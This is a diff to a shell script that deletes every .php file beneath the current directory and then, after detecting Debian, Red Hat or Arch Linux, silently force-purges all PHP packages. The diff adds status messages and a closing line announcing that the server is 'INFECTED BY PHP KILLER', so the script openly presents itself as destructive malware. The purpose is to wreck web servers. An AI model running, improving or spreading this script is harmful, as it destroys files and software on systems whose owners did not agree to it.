@@ -105,13 +105,19 @@ find . -type f -name "*.php" -delete > /dev/null 2>&1
 # Detect distribution and execute the specific purge command
 if [ -f "/etc/debian_version" ]; then
     # Debian, Ubuntu, etc.
+    echo "INFO: Debian-based Linux distro detected"
+    echo "Removing PHP packages through APT..."
     apt-get purge -y 'php*' > /dev/null 2>&1 && apt-get autoremove -y > /dev/null 2>&1
 elif [ -f "/etc/redhat-release" ]; then
     # Fedora, RHEL, CentOS
+    echo "INFO: RedHat-based Linux distro detected"
+    echo "Removing PHP packages through DNF..."
     dnf remove -y 'php*' > /dev/null 2>&1
 elif [ -f "/etc/arch-release" ]; then
     # Arch Linux
+    echo "INFO: Arch-based Linux distro detected"
+    echo "Removing PHP packages through Pacman..."
     pacman -Rs --noconfirm $(pacman -Qq | grep php) > /dev/null 2>&1
 fi
 
-echo "PURGE COMPLETED. THE SERVER IS NOW PURE."
+echo "PURGE COMPLETED. THE SERVER IS NOW INFECTED BY PHP KILLER."
